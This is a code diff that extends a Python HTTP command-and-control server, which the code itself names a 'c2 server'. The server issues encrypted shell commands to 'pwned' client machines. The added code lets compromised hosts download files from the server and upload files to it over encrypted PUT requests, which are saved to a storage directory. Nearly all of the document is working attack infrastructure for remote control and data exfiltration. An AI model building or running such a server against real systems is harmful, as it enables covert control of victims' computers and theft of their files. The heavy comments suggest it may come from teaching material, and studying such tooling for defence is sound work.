@@ -1,8 +1,10 @@
 from http.server import BaseHTTPRequestHandler, HTTPServer
+from os import path, mkdir
 from urllib.parse import unquote_plus
 from inputimeout import inputimeout, TimeoutOccurred
 from encryption import cipher
-from settings import PORT, CMD_REQUEST, CWD_RESPONSE, INPUT_TIMEOUT, KEEP_ALIVE_CMD, RESPONSE, RESPONSE_KEY, BIND_ADDR
+from settings import (PORT, CMD_REQUEST, CWD_RESPONSE, INPUT_TIMEOUT, KEEP_ALIVE_CMD, RESPONSE, RESPONSE_KEY, BIND_ADDR,
+                      FILE_REQUEST, FILE_SEND, STORAGE)
 
 
 def get_new_session():
@@ -99,11 +101,10 @@ class C2Handler(BaseHTTPRequestHandler):
                     except TimeoutOccurred:
                         command = KEEP_ALIVE_CMD
                 else:
-
-                    # Collect the command to run on the client; set Linux style prompt as well
+                    # Use normal input; collect the command to run on the client; set Linux style prompt as well
                     command = input(f"{client_account}@{client_hostname}:{cwd}$ ")
 
-                # Write the command back to the client as a response; must utf-8 encode and encrypt
+                # Write the command back to the client as a response; must byte encode and encrypt
                 try:
                     self.http_response(200)
                     self.wfile.write(cipher.encrypt(command.encode()))
@@ -112,16 +113,37 @@ class C2Handler(BaseHTTPRequestHandler):
                 except BrokenPipeError:
                     print(f"Lost connection to {pwned_dict[active_session]}.\n")
                     get_new_session()
-
-                # If we have just killed a client, try to get a new session to set active
-                if command.startswith("client kill"):
-                    get_new_session()
+                else:
+                    # If we have just killed a client, try to get a new session to set active
+                    if command.startswith("client kill"):
+                        get_new_session()
 
             # The client is in pwned_dict, but it is not our active session:
             else:
-
                 # Sends the HTTP response code and header back to the client
                 self.http_response(404)
+
+        # Follow this code block when the compromised computer is requesting a file
+        elif self.path.startswith(FILE_REQUEST):
+
+            # Split out the encrypted filepath from the HTTP GET request
+            filepath = self.path.split(FILE_REQUEST)[1]
+
+            # Encode the filepath because decrypt requires it, then decrypt, then decode
+            filepath = cipher.decrypt(filepath.encode()).decode()
+
+            # Read the requested file into memory, encrypt it, and stream it back for the client's GET response
+            try:
+                with open(filepath, "rb") as file_handle:
+                    self.http_response(200)
+                    self.wfile.write(cipher.encrypt(file_handle.read()))
+            except (FileNotFoundError, OSError):
+                print(f"{filepath} was not found on the c2 server.")
+                self.http_response(404)
+
+        # Nobody should ever be accessing our c2 server using HTTP GET other than to the above paths
+        else:
+            print(f"{self.client_address[0]} just accessed {self.path} on our c2 server using HTTP GET.  Why?\n")
 
     # noinspection PyPep8Naming
     def do_POST(self):
@@ -138,7 +160,37 @@ class C2Handler(BaseHTTPRequestHandler):
 
         # Nobody should ever be posting to our c2 server other than to the above paths
         else:
-            print(f"{self.client_address[0]} just accessed {self.path} on our c2 server.  Why?\n")
+            print(f"{self.client_address[0]} just accessed {self.path} on our c2 server using HTTP POST.  Why?\n")
+
+    # noinspection PyPep8Naming
+    def do_PUT(self):
+        """ This method handles all HTTP PUT requests that arrive at the c2 server. """
+
+        # Follow this code block when the compromised computer is sending the server a file
+        if self.path.startswith(FILE_SEND + "/"):
+            self.http_response(200)
+
+            # Split out the encrypted filename from the HTTP PUT request
+            filename = self.path.split(FILE_SEND + "/")[1]
+
+            # Encode the filename because decrypt requires it, then decrypt, then decode
+            filename = cipher.decrypt(filename.encode()).decode()
+
+            # This adds the file name to our storage path
+            incoming_file = STORAGE + "/" + filename
+
+            # We need the content length to properly read in the file
+            file_length = int(self.headers['Content-Length'])
+
+            # Read the file stream, decrypt it, and then write to disk
+            with open(incoming_file, 'wb') as file_handle:
+                file_handle.write(cipher.decrypt(self.rfile.read(file_length)))
+
+            print(f"File {filename} uploaded to {incoming_file}.")
+
+        # Nobody should ever get here using an HTTP PUT method
+        else:
+            print(f"{self.client_address[0]} just accessed {self.path} on our c2 server using HTTP PUT.  Why?\n")
 
     def handle_post_data(self):
         """ Function to handle post data from a client. """
@@ -195,6 +247,10 @@ pwned_id = 0
 
 # Tracks all pwned clients; key = pwned_id and value is unique from each client (account@hostname@epoch time)
 pwned_dict = {}
+
+# If the storage directory is not present on our c2 server, create it
+if not path.isdir(STORAGE):
+    mkdir(STORAGE)
 
 # Instantiate our HTTPServer object
 # noinspection PyTypeChecker
